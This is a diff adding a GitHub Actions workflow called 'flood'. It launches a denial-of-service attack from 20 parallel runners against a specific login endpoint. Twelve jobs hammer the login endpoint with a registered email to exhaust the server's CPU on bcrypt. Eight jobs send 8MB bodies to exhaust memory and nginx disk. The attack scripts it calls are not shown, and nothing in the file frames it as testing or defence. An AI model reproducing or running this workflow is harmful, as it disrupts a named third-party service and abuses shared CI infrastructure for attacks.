@@ -1,0 +1,63 @@
+name: flood
+
+# 手动触发: Actions -> flood -> Run workflow
+# 20 个 runner 并行 (12 个 bcrypt CPU 洪泛 + 8 个 8MB 大包内存/磁盘洪泛)
+on:
+  workflow_dispatch:
+    inputs:
+      url:
+        description: "target login endpoint"
+        default: "https://api.xjzznb.xyz/api/v1/auth/login"
+      email:
+        description: "registered email (triggers server bcrypt)"
+        default: "3694512240@qq.com"
+      duration:
+        description: "seconds per job (<=600)"
+        default: "540"
+      login_conc:
+        default: "400"
+      body_mb:
+        default: "8"
+      body_conc:
+        default: "20"
+
+jobs:
+  login:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 12
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp
+      - name: login flood (bcrypt CPU)
+        run: |
+          python3 dos_login.py --url "${{ inputs.url }}" --email "${{ inputs.email }}" \
+            --concurrency "${{ inputs.login_conc }}" --duration "${{ inputs.duration }}"
+
+  body:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 8
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp
+      - name: body flood (heap + nginx body temp)
+        run: |
+          python3 dos_body.py --url "${{ inputs.url }}" --email "${{ inputs.email }}" \
+            --size-mb "${{ inputs.body_mb }}" --concurrency "${{ inputs.body_conc }}" --duration "${{ inputs.duration }}"
